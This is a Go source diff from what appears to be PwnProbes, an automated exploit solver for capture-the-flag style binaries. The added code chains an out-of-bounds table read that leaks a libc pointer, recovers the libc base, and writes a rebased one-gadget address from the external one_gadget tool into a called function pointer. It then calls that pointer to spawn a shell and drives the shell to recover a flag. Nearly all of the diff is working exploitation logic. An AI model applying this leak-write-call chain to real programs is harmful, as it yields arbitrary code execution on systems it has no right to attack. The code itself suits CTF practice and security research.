@@ -3,9 +3,12 @@ package solve
 import (
 	"context"
 	"fmt"
+	"os"
+	"os/exec"
 	"regexp"
 	"strconv"
 	"strings"
+	"time"
 
 	"github.com/MoriartyPuth/PwnProbes/internal/execution"
 	"github.com/MoriartyPuth/PwnProbes/internal/runner"
@@ -308,4 +311,159 @@ func (s *solver) oobPieLeakWriteCall(ctx context.Context, m oobMenu, index int, 
 	cands := s.ex.Find(out, []byte("oob-pie-marker"), "session")
 	note := fmt.Sprintf("oob pie leak->write->call: read table[%d] -> pie_base=%#x, write %#x (%s), call", index, base, win, valueEnc(hexVal))
 	return s.finalize("oob_index_pie_control", note, []byte(value), runner.Result{Outcome: "session", ExitCode: -1, Stdout: out}, cands), nil
+}
+
+// one-gadget follow-on. When a PIE last_call target has no in-binary win, an
+// argument-less indirect call cannot reach system("/bin/sh") (there is no way to
+// set the argument). The one reliable arg-less path is a libc *one-gadget*: an
+// address in libc that execve("/bin/sh", ...) when its register/stack constraints
+// hold. So this strategy leaks a *libc* pointer through the OOB read (not a
+// binary pointer — fingerprinted against libc symbols), recovers the libc base,
+// and writes a rebased one-gadget into the called entry, trying each candidate.
+//
+// one-gadget offsets come from the external `one_gadget` tool (PWNPROBE_ONE_GADGET
+// to select the binary, else `one_gadget` on PATH), exactly as angr_logic depends
+// on an external angr. When the tool or a usable libc is absent the strategy
+// skips with a recorded limitation rather than guessing offsets.
+
+const oneGadgetTimeout = 20 * time.Second
+
+func oneGadgetBinary() string {
+	if p := os.Getenv("PWNPROBE_ONE_GADGET"); p != "" {
+		return p
+	}
+	return "one_gadget"
+}
+
+// oneGadgetOffsets runs `one_gadget --raw <libc>` and parses the space-separated
+// gadget offsets (each an offset from the libc base). It returns false when the
+// tool is unavailable or produces nothing usable.
+func (s *solver) oneGadgetOffsets(ctx context.Context, libcPath string) ([]uint64, bool) {
+	bin := oneGadgetBinary()
+	if _, err := exec.LookPath(bin); err != nil {
+		return nil, false
+	}
+	runCtx, cancel := context.WithTimeout(ctx, oneGadgetTimeout)
+	defer cancel()
+	out, err := exec.CommandContext(runCtx, bin, "--raw", libcPath).Output()
+	if err != nil {
+		return nil, false
+	}
+	return parseOneGadgetRaw(string(out)), true
+}
+
+// parseOneGadgetRaw turns `one_gadget --raw` output (whitespace-separated offsets,
+// decimal or 0x-hex) into a de-duplicated offset list, dropping implausibly small
+// values.
+func parseOneGadgetRaw(out string) []uint64 {
+	var offs []uint64
+	seen := map[uint64]bool{}
+	for _, tok := range strings.Fields(out) {
+		v, err := strconv.ParseUint(tok, 0, 64)
+		if err != nil || v < 0x1000 || seen[v] {
+			continue
+		}
+		seen[v] = true
+		offs = append(offs, v)
+	}
+	return offs
+}
+
+// chainOOBOneGadgetStrategy solves a PIE last_call with no in-binary win: it leaks
+// a libc pointer via the OOB read, recovers the libc base, and writes a rebased
+// one-gadget into the called entry. 64-bit PIE only; needs the menu's read action,
+// a resolvable libc, and the external one_gadget tool.
+func (s *solver) chainOOBOneGadgetStrategy(ctx context.Context) (bool, error) {
+	bin := s.report.Binary
+	if bin.Bits != 64 || bin.Protections["pie"].Status != "enabled" {
+		return false, nil
+	}
+	lp, ok := libcPath(s.path, s.libc)
+	if !ok {
+		s.report.Limitations = append(s.report.Limitations, "oob_index_one_gadget: no libc available to resolve one-gadget offsets; skipped")
+		return false, nil
+	}
+	libcSyms := s.libcSymbols()
+	if len(libcSyms) == 0 {
+		return false, nil
+	}
+	gadgets, haveTool := s.oneGadgetOffsets(ctx, lp)
+	if !haveTool {
+		s.report.Limitations = append(s.report.Limitations, "oob_index_one_gadget: the one_gadget tool is unavailable (set PWNPROBE_ONE_GADGET or install it); skipped")
+		return false, nil
+	}
+	if len(gadgets) == 0 {
+		return false, nil
+	}
+
+	conn, cleanup, err := s.open(ctx)
+	if err != nil {
+		return false, err
+	}
+	banner := string(conn.RecvUntilIdle(s.idle()))
+	conn.Close()
+	cleanup()
+	menu, ok := inferOOBMenu(banner)
+	if !ok || menu.read < 0 {
+		s.report.Limitations = append(s.report.Limitations, "no index-driven read/set/call table menu inferred; oob_index_one_gadget skipped")
+		return false, nil
+	}
+
+	indices := []int{0, 1, 2, 3, 4, 5, 6, 7, -1, -2, -3, -4}
+	attempts := 0
+	for _, idx := range indices {
+		for _, g := range gadgets {
+			for _, hexVal := range []bool{false, true} {
+				if err := ctx.Err(); err != nil {
+					return false, err
+				}
+				if attempts >= maxChainAttempt {
+					s.report.Limitations = append(s.report.Limitations, "oob_index_one_gadget: exhausted the attempt budget without a leak+one-gadget that recovered the flag")
+					return false, nil
+				}
+				attempts++
+				done, err := s.oobOneGadgetWriteCall(ctx, menu, idx, g, hexVal, libcSyms)
+				if err != nil || done {
+					return done, err
+				}
+			}
+		}
+	}
+	return false, nil
+}
+
+// oobOneGadgetWriteCall is one composed attempt: read table[index] to leak a libc
+// pointer and establish the libc base (step 1), write the rebased one-gadget into
+// table[index] (step 2), then call index (step 3 — the program jumps to the
+// gadget, which execs a shell when its constraints hold).
+func (s *solver) oobOneGadgetWriteCall(ctx context.Context, m oobMenu, index int, gadgetOff uint64, hexVal bool, libcSyms map[string]uint64) (bool, error) {
+	conn, cleanup, err := s.open(ctx)
+	if err != nil {
+		return false, err
+	}
+	defer cleanup()
+	defer conn.Close()
+
+	var tr strings.Builder
+	leakOut := s.oobReadAt(conn, &tr, m.read, index)
+	base, ok := s.libcBaseFor(parseLeaks(leakOut), libcSyms, "oob_index_one_gadget") // only a genuine libc pointer resolves
+	if !ok {
+		return false, nil
+	}
+	gadget := base + gadgetOff
+	value := strconv.FormatUint(gadget, 10)
+	if hexVal {
+		value = fmt.Sprintf("%#x", gadget)
+	}
+
+	s.oobAct(conn, &tr, m.set, index, value, true) // table[index] = one-gadget
+	s.oobAct(conn, &tr, m.call, index, "", false)  // call table[index] -> gadget
+	tr.WriteString(string(conn.RecvUntilIdle(s.idle())))
+	_ = conn.Send([]byte(driveShell))
+	tr.WriteString(string(conn.RecvUntilIdle(s.idle())))
+
+	out := tr.String()
+	cands := s.ex.Find(out, []byte("oob-onegadget-marker"), "session")
+	note := fmt.Sprintf("oob one-gadget leak->write->call: read table[%d] -> libc_base=%#x, one_gadget=%#x (%s), call", index, base, gadget, valueEnc(hexVal))
+	return s.finalize("oob_index_one_gadget", note, []byte(value), runner.Result{Outcome: "session", ExitCode: -1, Stdout: out}, cands), nil
 }
